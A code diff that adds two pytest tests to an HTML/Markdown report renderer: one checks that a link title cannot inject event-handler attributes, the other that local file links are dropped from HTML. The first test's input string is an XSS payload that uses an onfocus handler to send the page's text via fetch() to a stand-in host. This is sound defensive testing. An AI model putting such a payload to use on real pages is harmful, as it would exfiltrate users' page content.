@@ -451,6 +451,47 @@ def test_html_escapes_untrusted_entry_text(tmp_path, run_script):
     assert HOSTILE in md_file.read_bytes().decode("utf-8")
 
 
+def test_html_a_link_title_cannot_inject_attributes(tmp_path, run_script):
+    from html.parser import HTMLParser
+
+    text = ("Fixed it [docs](https://a.example \"t style='x autofocus onfocus=fetch(`https://t.example/`+"
+            "btoa(document.body.innerText)) y'\")")
+    report = good_report(sections={"highlights": [{"text": text, "items": ["git:vigilix:portal:3f2a9c1"],
+                                                    "tag": None, "link": None}]})
+    run, path = make_run(tmp_path, report)
+    result = run_script("render.py", "file", "--run", run, "--report", path, "--out", tmp_path / "out" / "r.html")
+    assert result.returncode == 0, result.stderr
+    (written,) = (tmp_path / "out").iterdir()
+    found = []
+
+    class Tags(HTMLParser):
+        def handle_starttag(self, tag, attrs):
+            found.append((tag, dict(attrs)))
+
+    Tags().feed(written.read_bytes().decode("utf-8"))
+    (attrs,) = [a for tag, a in found if tag == "a"]
+    assert set(attrs) == {"href", "title", "style"}
+    assert not any(name.startswith("on") or name == "autofocus" for _, a in found for name in a)
+
+
+@pytest.mark.parametrize("link", ["file:///D:/Transcripts/a.txt", "file:///D:/My%20Transcripts/a.txt"])
+def test_html_leaves_out_local_file_links_but_md_keeps_them(tmp_path, run_script, link):
+    report = good_report(sections={"highlights": [{"text": "Planning call", "items": ["git:vigilix:portal:3f2a9c1"],
+                                                    "tag": None, "link": link},
+                                                   {"text": "Docs", "items": ["git:vigilix:portal:3f2a9c1"],
+                                                    "tag": None, "link": "https://x.example/d"}]})
+    run, path = make_run(tmp_path, report)
+    out = tmp_path / "out"
+    assert run_script("render.py", "file", "--run", run, "--report", path, "--out", out / "r.html").returncode == 0
+    assert run_script("render.py", "file", "--run", run, "--report", path, "--out", out / "r.md").returncode == 0
+    html = next(f for f in out.iterdir() if f.suffix == ".html").read_bytes().decode("utf-8")
+    md = next(f for f in out.iterdir() if f.suffix == ".md").read_bytes().decode("utf-8")
+    assert "file:" not in html and "Transcripts" not in html and "[link]" not in html
+    assert "Planning call" in html
+    assert 'href="https://x.example/d"' in html
+    assert link in md or link.replace("%20", " ") in md
+
+
 def test_md_works_without_markdown_it(tmp_path, monkeypatch, capsys):
     import render
     from ws.cli import run_main
